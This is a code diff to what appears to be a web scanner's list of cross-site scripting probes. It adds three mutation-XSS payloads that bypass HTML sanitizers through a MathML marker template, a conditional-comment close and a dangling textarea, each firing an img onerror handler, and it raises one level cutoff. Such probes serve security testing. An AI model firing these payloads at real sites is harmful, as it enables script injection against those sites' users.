@@ -271,9 +271,24 @@ const XSS_PROBES = [
   // turns the handler string into an array, Function/eval executes the
   // localName portion (same PortSwigger research writeup).
   { name: "tagname-part-eval", t: `<{C} onfocus="event=localName;part=onfocus,onfocus=Function,eval(part[1])()" tabindex=1 autofocus>`, kinds: ["tag"] },
+  // --- community additions 2026-12-14 (web-indexed writeup roundup) ---
+  // Marker processing-instruction mXSS: <template for> streams its contents
+  // to the <?marker?> inside MathML, where <style> is not raw text, so the
+  // img the sanitizer saw as inert style text becomes a live tag
+  // (PortSwigger Research, "HyperText Mischief Language", Dec 2 2026).
+  { name: "mxss-marker-template", t: '<div><math><?marker name="x"?></math></div><template for="x"><style><img src=x onerror={C}></style></template>', kinds: ["tag"] },
+  // AntiSamy conditional-comment close: stripping [if IE] glues the dashes
+  // into ---!>, which browsers treat as a comment close (--!>) even though
+  // the serializer only checked for -->, freeing the img (same research).
+  { name: "mxss-conditional-comment", t: "<div><!-- --[if IE]-!><img src=x onerror={C}> --></div>", kinds: ["tag"] },
+  // Dangling-textarea breakout: a sanitizer that serializes an empty
+  // textarea as <textarea/> leaves the browser inside a textarea, so the
+  // </textarea> hidden in this title attribute ends it and the trailing
+  // img becomes live (same research).
+  { name: "mxss-textarea-title", t: '<img title="</textarea><img src=x onerror={C}>">', kinds: ["tag"] },
 ];
 
-const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 47 };
+const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 50 };
 
 /* ------------------------------------------------------------------ */
 /* SSTI — distinctive-math probes (detection only)                     */
